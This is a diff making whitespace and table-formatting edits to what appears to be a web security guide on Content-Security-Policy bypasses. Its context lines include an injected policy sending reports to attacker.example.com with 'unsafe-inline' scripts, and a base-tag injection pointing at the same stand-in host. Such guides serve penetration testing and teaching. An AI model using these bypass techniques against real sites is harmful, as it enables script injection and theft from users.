@@ -37,6 +37,7 @@ Host: target.example.com
 ```
 
 Resulting CSP:
+
 ```
 Content-Security-Policy: ...; report-uri https://attacker.example.com/report;script-src-elem 'unsafe-inline'
 ```
@@ -116,7 +117,7 @@ Host: attacker.example.com
 ## CSP Directive Reference
 
 | Directive | Controls |
-|-----------|----------|
+| ----------- | ---------- |
 | `script-src` | Origins/nonces/hashes for scripts |
 | `script-src-elem` | `<script>` elements (overrides `script-src` when present, Chrome) |
 | `img-src` | Image origins |
@@ -132,6 +133,7 @@ Content-Security-Policy: script-src 'nonce-r4nd0mV4lu3'
 ```
 
 **Bypass conditions:**
+
 - Nonce predictable or reused
 - Attacker can inject into element carrying valid nonce
 - `base-uri` unrestricted + scripts load via relative paths → `<base href="https://attacker.example.com/">`
@@ -139,7 +141,7 @@ Content-Security-Policy: script-src 'nonce-r4nd0mV4lu3'
 ## `frame-ancestors` vs X-Frame-Options
 
 | Feature | `frame-ancestors` (CSP) | `X-Frame-Options` |
-|---------|------------------------|-------------------|
+| --------- | ------------------------ | ------------------- |
 | Values | `'none'`, `'self'`, specific origins, wildcards | `DENY`, `SAMEORIGIN`, `ALLOW-FROM` (deprecated) |
 | Multiple origins | Supported | Not supported |
 | `<meta>` delivery | Not supported | Not supported |
